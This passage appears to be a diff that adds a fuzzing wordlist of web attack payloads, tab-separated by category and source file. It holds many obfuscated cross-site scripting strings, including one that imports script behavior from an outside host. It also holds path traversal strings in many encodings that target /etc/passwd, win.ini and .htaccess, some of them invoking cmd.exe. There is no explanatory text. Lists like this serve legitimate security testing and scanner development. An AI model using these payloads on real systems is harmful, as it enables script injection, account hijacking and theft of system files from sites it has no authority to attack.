+[!+[]+!+[]+!+[]+!+[]+!+[]]])()</script>
+xss	IntrudersXSS.txt	<img src=1 alt=al lang=ert onerror=top[alt+lang](0)>
+xss	IntrudersXSS.txt	<</script/script><script>eval('\\u'+'0061'+'lert(1)')//</script>
+xss	IntrudersXSS.txt	<</script/script><script ~~~>\u0061lert(1)</script ~~~>
+xss	IntrudersXSS.txt	<svg><x><script>alert&#40;&#39;1&#39;&#41</x>
+xss	IntrudersXSS.txt	<iframe src=""/srcdoc='&lt;svg onload&equals;alert&lpar;1&rpar;&gt;'>
+xss	XSSDetection.txt	%3c%73%63%72%69%70%74%3e%61%6c%65%72%74%28%22%48%69%22%29%3b%3c%2f%73%63%72%69%70%74%3e
+xss	XSSDetection.txt	48e71%3balert(1)//503466e3
+xss	XSSDetection.txt	a29b1%3balert(888)//a62b7156d82
+xss	XSSDetection.txt	%f6%22%20onmouseover%3dprompt(941634)%20
+xss	XSSDetection.txt	" onerror=alert()1 a="
+xss	XSSDetection.txt	style=xss:expression(alert(1))
+xss	XSSDetection.txt	<a href="javascript:alert(1)">ssss</a>
+xss	XSSDetection.txt	+ADw-script+AD4-alert(+ACc-xss+ACc-)+ADw-+AC8-script+AD4-
+xss	XSSDetection.txt	<%00script>alert(‘XSS’)<%00/script>
+xss	XSSDetection.txt	<%tag    onmouseover="(alert('XSS'))"> is invalid. <%br />
+xss	XSSDetection.txt	c="javascript:";
+xss	XSSDetection.txt	d="alert('XSS');\")";
+xss	XSSDetection.txt	<HTML xmlns:xss>
+xss	XSSDetection.txt	<?import namespace="xss" implementation="http://ha.ckers.org/xss.htc">
+xss	XSSDetection.txt	<xss:xss>XSS</xss:xss>
+xss	XSSDetection.txt	<XML ID=I><X><C><![CDATA[<IMG SRC="javas]]><![CDATA[cript:alert('XSS');">]]>
+xss	XSSDetection.txt	<XML ID="xss"><I><B>&lt;IMG SRC="javas<!-- -->cript:alert('XSS')"&gt;</B></I></XML>
+xss	XSSDetection.txt	<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
+xss	XSSDetection.txt	<XML SRC="xsstest.xml" ID=I></XML>
+xss	XSSDetection.txt	<?import namespace="t" implementation="#default#time2">
+xss	XSSDetection.txt	echo('IPT>alert("XSS")</SCRIPT>'); ?>
+xss	xss_alert_identifiable.txt	"`'><script>\xE2\x80\xA8javascript:alert(6025)</script>
+xss	xss_alert_identifiable.txt	<script>if("x\\xE1\x96\x89".length==2) { javascript:alert(0670);}</script>
+xss	xss_alert_identifiable.txt	<a href="javas\x09cript:javascript:alert(2104)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	ABC<div style="x:\xEF\xBB\xBFexpression(javascript:alert(4961)">DEF
+xss	xss_alert_identifiable.txt	"/><img/onerror=\x22javascript:alert(0795)\x22src=xxx:x />
+xss	xss_alert_identifiable.txt	<a href="\x07javascript:javascript:alert(5238)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<a href="\xE3\x80\x80javascript:javascript:alert(3574)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<title onPropertyChange title onPropertyChange="javascript:javascript:alert(5255)"></title onPropertyChange>
+xss	xss_alert_identifiable.txt	<a href="\x08javascript:javascript:alert(6145)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	`"'><img src=xxx:x \x0Conerror=javascript:alert(7465)>
+xss	xss_alert_identifiable.txt	<STYLE>li {list-style-image: url("javascript:alert(7774)");}</STYLE><UL><LI>XSS</br>
+xss	xss_alert_identifiable.txt	<style>*{x:ｅｘｐｒｅｓｓｉｏｎ(javascript:alert(9593))}</style>
+xss	xss_alert_identifiable.txt	`"'><img src=xxx:x \x27onerror=javascript:alert(9088)>
+xss	xss_alert_identifiable.txt	`"'><img src=xxx:x \x2Fonerror=javascript:alert(2873)>
+xss	xss_alert_identifiable.txt	<script\x0Ctype="text/javascript">javascript:alert(4348);</script>
+xss	xss_alert_identifiable.txt	<img src=`xx:xx`onerror=alert(4153)>
+xss	xss_alert_identifiable.txt	<body onLoad body onLoad="javascript:javascript:alert(4710)"></body onLoad>
+xss	xss_alert_identifiable.txt	<video src=1 href=1 onerror="javascript:alert(8771)"></video>
+xss	xss_alert_identifiable.txt	<img src=x onerror=\x09"javascript:alert(9439)">
+xss	xss_alert_identifiable.txt	<a href="javas\x01cript:javascript:alert(4927)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<a href="\x06javascript:javascript:alert(4589)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<img\x13src=x onerror="javascript:alert(6931)">
+xss	xss_alert_identifiable.txt	<script\x09type="text/javascript">javascript:alert(9200);</script>
+xss	xss_alert_identifiable.txt	<TABLE BACKGROUND="javascript:alert(3412)">
+xss	xss_alert_identifiable.txt	"`'><script>\xE2\x80\xAFjavascript:alert(6931)</script>
+xss	xss_alert_identifiable.txt	<a href="\x1Djavascript:javascript:alert(7241)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<svg onUnload svg onUnload="javascript:javascript:alert(8161)"></svg onUnload>
+xss	xss_alert_identifiable.txt	<STYLE type="text/css">BODY{background:url("javascript:javascript:alert(0031)")}</STYLE>
+xss	xss_alert_identifiable.txt	<style></style\x20<img src="about:blank" onerror=javascript:alert(1779)//></style>
+xss	xss_alert_identifiable.txt	<body onResize body onResize="javascript:javascript:alert(6836)"></body onResize>
+xss	xss_alert_identifiable.txt	<a href="\x0Cjavascript:javascript:alert(7355)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<div style=width:1px;filter:glow onfilterchange=javascript:alert(6218)>x
+xss	xss_alert_identifiable.txt	<html onMouseOut html onMouseOut="javascript:javascript:alert(9460)"></html onMouseOut>
+xss	xss_alert_identifiable.txt	ABC<div style="x:\xE2\x80\x84expression(javascript:alert(3110)">DEF
+xss	xss_alert_identifiable.txt	<STYLE>@im\port'\ja\vasc\ript:alert(4421)';</STYLE>
+xss	xss_alert_identifiable.txt	`"'><img src=xxx:x \x0Bonerror=javascript:alert(5601)>
+xss	xss_alert_identifiable.txt	<a href="\x1Ejavascript:javascript:alert(2026)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<body onload body onload="javascript:javascript:alert(8185)"></body onload>
+xss	xss_alert_identifiable.txt	<IMG SRC=&{javascript:alert(5562);};>
+xss	xss_alert_identifiable.txt	<a href="\x04javascript:javascript:alert(3228)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	'`"><\x3Cscript>javascript:alert(6149)</script>
+xss	xss_alert_identifiable.txt	<applet onreadystatechange applet onreadystatechange="javascript:javascript:alert(9760)"></applet onreadystatechange>
+xss	xss_alert_identifiable.txt	<body onpagehide body onpagehide="javascript:javascript:alert(9591)"></body onpagehide>
+xss	xss_alert_identifiable.txt	<input type="text" value=`` <div/onmouseover='alert(2702)'>X</div>
+xss	xss_alert_identifiable.txt	<a href="\xE2\x80\x85javascript:javascript:alert(9704)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<FRAMESET><FRAME SRC="javascript:alert(8041);"></FRAMESET>
+xss	xss_alert_identifiable.txt	"'`>ABC<div style="font-family:'foo'\x7Dx:expression(javascript:alert(6153);/*';">DEF
+xss	xss_alert_identifiable.txt	<a href="\xE2\x80\x83javascript:javascript:alert(4112)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<a href="javas\x0Acript:javascript:alert(9124)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<a href="\xE2\x80\x82javascript:javascript:alert(8231)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<BASE HREF="javascript:alert(5002);//">
+xss	xss_alert_identifiable.txt	"`'><script>\x2Bjavascript:alert(1170)</script>
+xss	xss_alert_identifiable.txt	<a href="javascript\x3Ajavascript:alert(1812)" id="fuzzelement1">test</a>
+xss	xss_alert_identifiable.txt	<script>+-+-1-+-+alert(4141)</script>
+xss	xss_alert_identifiable.txt	<--`<img/src=` onerror=alert(0276)> --!>
+xss	xss_alert_identifiable.txt	<img \x11src=x onerror="javascript:alert(7333)">
+xss	xss_alert_identifiable.txt	<? echo('<SCR)';echo('IPT>alert(1011)</SCRIPT>'); ?>
+xss	xss_alert_identifiable.txt	<img src=1 href=1 onerror="javascript:alert(4971)"></img>
+xss	xss_alert_identifiable.txt	"`'><script>\xE2\x80\x85javascript:alert(6524)</script>
+xss	xss_alert_identifiable.txt	ABC<div style="x:\xE2\x80\x8Bexpression(javascript:alert(9040)">DEF
+xss	xss_payloads_quick.txt	javascript:alert(1)//INJECTX
+xss	xss_payloads_quick.txt	<img onload=alert(1)>//INJECTX
+xss	xss_payloads_quick.txt	<img src=x onerror=prompt(1)>//INJECTX
+xss	xss_payloads_quick.txt	<a href="javascript:alert(1)" onmouseover=alert(1)>INJECTX HOVER</a>
+xss	xss_payloads_quick.txt	<svg><script>/<@/>alert(1)</script>//INJECTX
+xss	xss_payloads_quick.txt	<svg/onload=alert(/INJECTX/)>
+xss	xss_payloads_quick.txt	<iframe/onload=alert(/INJECTX/)>
+xss	xss_payloads_quick.txt	<svg/onload=alert`INJECTX`>
+xss	xss_payloads_quick.txt	}alert(/INJECTX/);{//
+xss	xss_payloads_quick.txt	<h1/onclick=alert(1)>a//INJECTX
+xss	xss_payloads_quick.txt	<video><source onerror="javascript:alert(1)">//INJECTX
+xss	xss_payloads_quick.txt	<input autofocus onfocus=alert(1)>//INJECTX
+xss	xss_payloads_quick.txt	<select autofocus onfocus=alert(1)>//INJECTX
+xss	xss_payloads_quick.txt	<button form=test onformchange=alert(1)>//INJECTX
+xss	xss_payloads_quick.txt	<script>$=1,alert($)</script>//INJECTX
+xss	xss_payloads_quick.txt	<marguee/onstart=alert(1)>//INJECTX
+xss	xss_payloads_quick.txt	<script>alert(1)//INJECTX
+path_traversal	deep_traversal.txt	.\/\.\.\/\.\.\/\.\etc/passwd
+path_traversal	deep_traversal.txt	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\..\..\..\etc/passwd
+path_traversal	deep_traversal.txt	%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cetc/passwd
+path_traversal	deep_traversal.txt	%252e%252e/%252e%252e/etc/passwd
+path_traversal	deep_traversal.txt	.../.../.../.../etc/passwd
+path_traversal	deep_traversal.txt	///%2e%2e%2f%2e%2e%2fetc/passwd
+path_traversal	deep_traversal.txt	..%%35%63etc/passwd
+path_traversal	deep_traversal.txt	..///..///..///..///..///..///..///etc/passwd
+path_traversal	deep_traversal.txt	..\..\\..\..\\\etc/passwd
+path_traversal	deep_traversal.txt	%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2fetc/passwd
+path_traversal	deep_traversal.txt	%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\etc/passwd
+path_traversal	deep_traversal.txt	././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././../../../../../../etc/passwd
+path_traversal	deep_traversal.txt	..0x5c..0x5c..0x5c..0x5c..0x5c..0x5c..0x5cetc/passwd
+path_traversal	deep_traversal.txt	///%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+path_traversal	deep_traversal.txt	%252e%252e%255c%252e%252e%255cetc/passwd
+path_traversal	deep_traversal.txt	%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\etc/passwd
+path_traversal	deep_traversal.txt	..\\\..\\\..\\\..\\\..\\\etc/passwd
+path_traversal	deep_traversal.txt	%252e%252e/%252e%252e/%252e%252e/etc/passwd
+path_traversal	deep_traversal.txt	../..//../..//../..//../etc/passwd
+path_traversal	deep_traversal.txt	..%255c..%255c..%255cetc/passwd
+path_traversal	deep_traversal.txt	.../.../.../.../.../.../.../.../etc/passwd
+path_traversal	deep_traversal.txt	%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	deep_traversal.txt	%c0%2e%c0%2e/etc/passwd
+path_traversal	deep_traversal.txt	%252e%252e/%252e%252e/%252e%252e/%252e%252e/etc/passwd
+path_traversal	deep_traversal.txt	///%2e%2e%2fetc/passwd
+path_traversal	deep_traversal.txt	..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd
+path_traversal	deep_traversal.txt	\\\%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cetc/passwd
+path_traversal	deep_traversal.txt	........................................................................../../../../../etc/passwd
+path_traversal	deep_traversal.txt	..///..///..///..///..///..///etc/passwd
+path_traversal	deep_traversal.txt	%25c0%25ae%25c0%25ae/etc/passwd
+path_traversal	deep_traversal.txt	..\..\..\..\..\..\etc/passwd
+path_traversal	deep_traversal.txt	%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215etc/passwd
+path_traversal	deep_traversal.txt	%uff0e%uff0e\%uff0e%uff0e\%uff0e%uff0e\%uff0e%uff0e\%uff0e%uff0e\%uff0e%uff0e\%uff0e%uff0e\etc/passwd
+path_traversal	deep_traversal.txt	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\..\..\..\..\..\etc/passwd
+path_traversal	deep_traversal.txt	..%uF025..%uF025..%uF025..%uF025..%uF025etc/passwd
+path_traversal	deep_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+path_traversal	deep_traversal.txt	%%32%65%%32%65/etc/passwd
+path_traversal	deep_traversal.txt	..%c1%9c..%c1%9c..%c1%9c..%c1%9cetc/passwd
+path_traversal	deep_traversal.txt	0x2e0x2e0x5c0x2e0x2e0x5c0x2e0x2e0x5c0x2e0x2e0x5c0x2e0x2e0x5cetc/passwd
+path_traversal	deep_traversal.txt	....\\....\\....\\....\\....\\etc/passwd
+path_traversal	deep_traversal.txt	../../../etc/passwd
+path_traversal	deep_traversal.txt	..%%32%66..%%32%66..%%32%66..%%32%66..%%32%66..%%32%66etc/passwd
+path_traversal	deep_traversal.txt	........................................................................../../../../etc/passwd
+path_traversal	deep_traversal.txt	..%uF025..%uF025..%uF025..%uF025..%uF025..%uF025..%uF025etc/passwd
+path_traversal	deep_traversal.txt	./.././.././.././.././.././.././.././../etc/passwd
+path_traversal	deep_traversal.txt	.\\..\\.\\..\\.\\..\\.\\..\\etc/passwd
+path_traversal	deep_traversal.txt	%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9cetc/passwd
+path_traversal	deep_traversal.txt	%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	deep_traversal.txt	/..\/..\/..\/..\/..\/..\/..\/..\etc/passwd
+path_traversal	deep_traversal.txt	../..//../..//../..//../..///etc/passwd
+path_traversal	deep_traversal.txt	%2e%2e%2e%2e%2f%2f%2e%2e%2e%2e%2f%2f%2e%2e%2e%2e%2f%2f%2e%2e%2e%2e%2f%2fetc/passwd
+path_traversal	deep_traversal.txt	..%uEFC8..%uEFC8..%uEFC8..%uEFC8..%uEFC8..%uEFC8etc/passwd
+path_traversal	deep_traversal.txt	.\\..\\.\\..\\.\\..\\.\\..\\.\\..\\.\\..\\etc/passwd
+path_traversal	deep_traversal.txt	..%c0%af..%c0%af..%c0%af..%c0%af..%c0%afetc/passwd
+path_traversal	deep_traversal.txt	..\\etc/passwd
+path_traversal	deep_traversal.txt	..%25c1%259c..%25c1%259cetc/passwd
+path_traversal	deep_traversal.txt	../..//etc/passwd
+path_traversal	deep_traversal.txt	..\\..\\..\\etc/passwd
+path_traversal	deep_traversal.txt	../..//../..//../..///etc/passwd
+path_traversal	deep_traversal.txt	..//etc/passwd
+path_traversal	directory_traversal.txt	\..\WINDOWS\win.ini
+path_traversal	directory_traversal.txt	\..\..\WINDOWS\win.ini
+path_traversal	directory_traversal.txt	\..\..\..\WINDOWS\win.ini
+path_traversal	directory_traversal.txt	\..\..\..\..\WINDOWS\win.ini
+path_traversal	directory_traversal.txt	\..\..\..\..\..\WINDOWS\win.ini
+path_traversal	directory_traversal.txt	%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%57%49%4e%44%4f%57%53%5c%77%69%6e%2e%69%6e%69
+path_traversal	directory_traversal.txt	%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%57%49%4e%44%4f%57%53%5c%77%69%6e%2e%69%6e%69
+path_traversal	directory_traversal.txt	%5c%2e%2e%5c%57%49%4e%44%4f%57%53%5c%77%69%6e%2e%69%6e%69
+path_traversal	directory_traversal.txt	%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%35%37%%34%39%%34%65%%34%34%%34%66%%35%37%%35%33%%35%63%%37%37%%36%39%%36%65%%32%65%%36%39%%36%65%%36%39
+path_traversal	directory_traversal.txt	%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%35%37%%34%39%%34%65%%34%34%%34%66%%35%37%%35%33%%35%63%%37%37%%36%39%%36%65%%32%65%%36%39%%36%65%%36%39
+path_traversal	directory_traversal.txt	%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%35%37%%34%39%%34%65%%34%34%%34%66%%35%37%%35%33%%35%63%%37%37%%36%39%%36%65%%32%65%%36%39%%36%65%%36%39
+path_traversal	directory_traversal.txt	..%5c..%5c..%5c..%5c../winnt/system32/cmd.exe?/c+dir+c:\
+path_traversal	directory_traversal.txt	..%5c..%5c..%5c..%5c..%5c../winnt/system32/cmd.exe?/c+dir+c:\
+path_traversal	directory_traversal.txt	..%5c..%5c..%5c..%5c..%5c..%5c..%5c../winnt/system32/cmd.exe?/c+dir+c:\
+path_traversal	directory_traversal.txt	..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c../winnt/system32/cmd.exe?/c+dir+c:\
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%77%69%6e%6e%74%2f%73%79%73%74%65%6d%33%32%2f%63%6d%64%2e%65%78%65%3f%2f%63%2b%64%69%72%2b%63%3a%5c
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%77%69%6e%6e%74%2f%73%79%73%74%65%6d%33%32%2f%63%6d%64%2e%65%78%65%3f%2f%63%2b%64%69%72%2b%63%3a%5c
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64
+path_traversal	directory_traversal.txt	%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%36%35%%37%34%%36%33%%32%66%%37%30%%36%31%%37%33%%37%33%%37%37%%36%34
+path_traversal	directory_traversal.txt	%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%36%35%%37%34%%36%33%%32%66%%37%30%%36%31%%37%33%%37%33%%37%37%%36%34
+path_traversal	directory_traversal.txt	%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%36%35%%37%34%%36%33%%32%66%%37%30%%36%31%%37%33%%37%33%%37%37%%36%34
+path_traversal	directory_traversal.txt	../../.htaccess
+path_traversal	directory_traversal.txt	%2e%2e%2f%2e%68%74%61%63%63%65%73%73
+path_traversal	directory_traversal.txt	%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%25%5c..%
+path_traversal	directory_traversal.txt	/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	directory_traversal.txt	/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	directory_traversal.txt	/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd
+path_traversal	directory_traversal.txt	/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/\..%2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..\..\\..\..\\..\..\\..\..\\\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..\\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%c0%5c..%c0%5c..%c0%5cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/.//..//.//..//.//..//etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\%c0%2e%c0%2e\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%u2215..%u2215..%u2215..%u2215..%u2215..%u2215etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%25c0%25ae%25c0%25ae%25c0%25afetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%2e%c0%2e%c0%2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\%25c0%25ae%25c0%25ae\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%%32%66..%%32%66etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%u2216..%u2216..%u2216..%u2216..%u2216..%u2216etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\..\..\..\..\..\..\..\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/\../\../\../etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%u2215..%u2215..%u2215etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66%%32%65%%32%65%%32%66etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/.\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%252e%252e%255cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259c%25c0%25ae%25c0%25ae%25c1%259cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\etc/passwd
